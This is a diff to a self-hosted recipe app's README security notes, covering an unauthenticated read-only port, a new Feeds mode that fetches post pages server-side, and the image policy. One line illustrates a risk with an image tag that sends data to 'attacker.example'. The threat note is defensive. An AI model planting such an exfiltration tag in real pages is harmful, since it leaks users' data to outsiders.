@@ -40,8 +40,11 @@ How it works:
 - **What to eat?** (port 8091, off by default) has no login either, and
   `RECIPE_APP_API_KEY` doesn't cover it: anyone who can reach the port can
   read every recipe it can pick, notes included, and download it (PDF, HTML,
-  JSON; Email PDF stays in the main app). It is plain `http://` and
-  read-only.
+  JSON; Email PDF stays in the main app). In its Feeds mode it also shows
+  the Feeds page's posts not dismissed or added, and reading one makes the
+  server fetch that post's page (only addresses already in the feeds,
+  through the link fetcher's guards). It is plain `http://` and read-only:
+  nothing it does marks a post seen.
 - **Other websites can't use the app through your browser.**
   - Requests must use an IP address, `localhost`, or a local name (`.local`,
     `.lan`, `.home.arpa`, `.internal`, or no dot). Any other name (a proxy
@@ -59,10 +62,10 @@ How it works:
     page (`#feeds`), the whole app allows images from any `https://` host:
     a future bug that let markup into a page could send data out in an
     image address (`<img src="https://attacker.example/?d=…">`). Scripts
-    and connections stay limited to the app, no referrer is sent, and the
-    What to eat? port keeps the strict rule. The blog sees your device's
-    address when the list is shown, unless the recipe list is set to
-    Titles. Thumbnails are kept only from `https://` addresses with a
+    and connections stay limited to the app, and no referrer is sent. The
+    What to eat? port allows them too, for its Feeds mode. The blog sees
+    your device's address when the list is shown, unless the recipe list
+    is set to Titles. Thumbnails are kept only from `https://` addresses with a
     public-looking name: no IP address, user name, other port,
     `localhost`, single-label or local name (`.local`, `.lan`, `.home`,
     `.internal`, `.localhost`). The name isn't looked up, so one whose DNS
